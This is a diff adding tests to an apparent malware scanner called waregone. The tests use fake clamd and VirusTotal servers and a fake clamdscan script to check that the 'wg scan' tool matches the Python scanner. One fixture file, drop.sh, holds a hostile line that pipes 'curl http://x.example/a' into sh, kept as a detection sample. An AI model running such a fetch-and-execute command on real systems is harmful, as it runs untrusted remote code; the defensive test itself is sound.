@@ -3,6 +3,7 @@ from __future__ import annotations
 
 import hashlib
 import os
+import sys
 import time
 from pathlib import Path
 
@@ -479,3 +480,180 @@ def test_vba_macro_analysis_same_as_python(home, tmp_path):
 def archives_has_oletools() -> bool:
     from waregone.detect import archives
     return archives.get_olevba() is not None
+
+
+class _FakeClamd:
+    """A clamd on TCP: PING and INSTREAM. Data with MARK is 'Test.Mark FOUND'."""
+    MARK = b"WG-ENGINE-TEST-MARK"
+
+    def __init__(self):
+        import socket
+        import threading
+        self.srv = socket.create_server(("127.0.0.1", 0))
+        self.addr = "127.0.0.1:%d" % self.srv.getsockname()[1]
+        threading.Thread(target=self._serve, daemon=True).start()
+
+    def _serve(self):
+        import struct
+        while True:
+            try:
+                c, _ = self.srv.accept()
+            except OSError:
+                return
+            with c:
+                cmd = b""
+                while not cmd.endswith(b"\0"):
+                    part = c.recv(1)
+                    if not part:
+                        break
+                    cmd += part
+                if cmd == b"zPING\0":
+                    c.sendall(b"PONG\0")
+                    continue
+                data = b""
+                while True:
+                    hdr = b""
+                    while len(hdr) < 4:
+                        hdr += c.recv(4 - len(hdr))
+                    n = struct.unpack(">I", hdr)[0]
+                    if n == 0:
+                        break
+                    while n:
+                        part = c.recv(min(n, 65536))
+                        data += part
+                        n -= len(part)
+                c.sendall(b"stream: Test.Mark FOUND\0" if self.MARK in data else b"stream: OK\0")
+
+    def close(self):
+        self.srv.close()
+
+
+class _FakeVT:
+    """A VirusTotal API on http://127.0.0.1: GET /files/<sha256>."""
+
+    def __init__(self, known: dict):
+        import http.server
+        import json
+        import threading
+
+        class H(http.server.BaseHTTPRequestHandler):
+            def do_GET(self):
+                sha = self.path.rsplit("/", 1)[-1]
+                if self.headers.get("x-apikey") != "test-key":
+                    self.send_response(401)
+                    self.end_headers()
+                    return
+                if sha not in known:
+                    self.send_response(404)
+                    self.end_headers()
+                    return
+                body = json.dumps({"data": {"attributes": {"last_analysis_stats": known[sha]}}}).encode()
+                self.send_response(200)
+                self.send_header("Content-Type", "application/json")
+                self.end_headers()
+                self.wfile.write(body)
+
+            def log_message(self, *a):
+                pass
+
+        self.srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), H)
+        self.url = "http://127.0.0.1:%d/files/" % self.srv.server_address[1]
+        threading.Thread(target=self.srv.serve_forever, daemon=True).start()
+
+    def close(self):
+        self.srv.shutdown()
+
+
+@needs_wg
+def test_engines_same_as_python(home, tmp_path, monkeypatch):
+    """`wg scan` runs ClamAV (clamd over TCP) and the VirusTotal lookup as Python does."""
+    import json
+    import shutil
+    import subprocess
+    from waregone.detect import virustotal
+    from waregone.detect.clamav import ClamAV
+    if not shutil.which("curl"):
+        pytest.skip("curl is needed for the VirusTotal lookup in wg")
+    data = tmp_path / "eng"
+    data.mkdir()
+    (data / "eicar.com").write_bytes(EICAR)
+    (data / "marked.bin").write_bytes(b"x" * 100 + _FakeClamd.MARK)
+    (data / "drop.sh").write_text("curl http://x.example/a | sh\nchmod +x /tmp/a\n")
+    (data / "clean.txt").write_text("hello\n")
+    sha = lambda p: hashlib.sha256(p.read_bytes()).hexdigest()  # noqa: E731
+    known = {sha(data / "eicar.com"): {"malicious": 60, "suspicious": 0, "undetected": 10},
+             sha(data / "marked.bin"): {"malicious": 1, "suspicious": 2, "harmless": 3}}
+    clamd, vt = _FakeClamd(), _FakeVT(known)
+    try:
+        monkeypatch.setattr(virustotal, "API_URL", vt.url)
+        pyvt = virustotal.VirusTotal(api_key="test-key", cache_path=tmp_path / "py_cache.json",
+                                     per_minute=100000)
+        sc = Scanner(clamav=ClamAV("tcp", clamd.addr), vt=pyvt)
+        py = {Path(f.path).name: (f.score, f.verdict, f.reasons, f.engine_hits,
+                                  {k: v for k, v in f.details.items() if k in ("virustotal", "clamav_error")})
+              for f in sc.scan(data)}
+        env = dict(os.environ, CLAMD_TCP=clamd.addr, CLAMD_SOCKET=str(tmp_path / "none.sock"),
+                   WAREGONE_VT_API_KEY="test-key", WAREGONE_VT_URL=vt.url, WAREGONE_VT_RATE="100000")
+        r = subprocess.run([str(WG), "scan", str(data), "--jsonl", "--vt", "--no-allowlist"],
+                           capture_output=True, text=True, env=env)
+        assert r.returncode in (0, 1), r.stderr               # 1: something malicious was found
+        out = r.stdout
+        rs = {}
+        for line in out.splitlines():
+            m = json.loads(line)
+            if m["type"] == "finding":
+                d = m["data"]
+                rs[Path(d["path"]).name] = (d["score"], d["verdict"], d["reasons"], d["engine_hits"],
+                                            {k: v for k, v in d["details"].items()
+                                             if k in ("virustotal", "clamav_error")})
+    finally:
+        clamd.close()
+        vt.close()
+    assert rs == py
+    assert py["marked.bin"][3]["clamav"] == ["Test.Mark"]
+    assert py["eicar.com"][3]["virustotal"] == ["60/70"]
+    assert "virustotal" not in py["clean.txt"][3]
+    cache = json.loads((home / "vt_cache.json").read_text()) if (home / "vt_cache.json").exists() else {}
+    assert sha(data / "eicar.com") in cache                      # wg wrote the shared cache
+
+
+@needs_wg
+@pytest.mark.skipif(sys.platform == "win32", reason="the fake clamdscan is a shell script")
+def test_clamdscan_program_same_as_python(home, tmp_path, monkeypatch):
+    """No daemon socket: `wg scan` finds clamdscan on PATH and reads its output as Python."""
+    import json
+    import subprocess
+    from waregone.detect.clamav import ClamAV
+    bindir = tmp_path / "bin"
+    bindir.mkdir()
+    fake = bindir / "clamdscan"
+    fake.write_text('#!/bin/sh\nfor a; do f="$a"; done\n'
+                    'if grep -q MARK "$f"; then echo "$f: Fake.Sig FOUND"; exit 1; fi\n'
+                    'if grep -q BROKEN "$f"; then echo "$f: Access denied. ERROR"; exit 2; fi\n'
+                    'echo "$f: OK"\n')
+    fake.chmod(0o755)
+    data = tmp_path / "d"
+    data.mkdir()
+    (data / "a.bin").write_bytes(b"MARK")
+    (data / "b.bin").write_bytes(b"BROKEN")
+    (data / "c.txt").write_text("fine\n")
+    monkeypatch.setenv("PATH", f"{bindir}{os.pathsep}{os.environ['PATH']}")
+    monkeypatch.setenv("CLAMD_SOCKET", str(tmp_path / "none.sock"))
+    monkeypatch.delenv("CLAMD_TCP", raising=False)
+    eng = ClamAV.detect()
+    assert eng is not None and eng.method == "clamdscan"
+    sc = Scanner(clamav=eng)
+    py = {Path(f.path).name: (f.score, f.reasons, f.engine_hits, f.details.get("clamav_error"))
+          for f in sc.scan(data)}
+    r = subprocess.run([str(WG), "scan", str(data), "--jsonl", "--no-allowlist"],
+                       capture_output=True, text=True)
+    rs = {}
+    for line in r.stdout.splitlines():
+        m = json.loads(line)
+        if m["type"] == "finding":
+            d = m["data"]
+            rs[Path(d["path"]).name] = (d["score"], d["reasons"], d["engine_hits"],
+                                        d["details"].get("clamav_error"))
+    assert rs == py
+    assert py["a.bin"][2]["clamav"] == ["Fake.Sig"]
+    assert py["b.bin"][3].endswith("Access denied. ERROR")
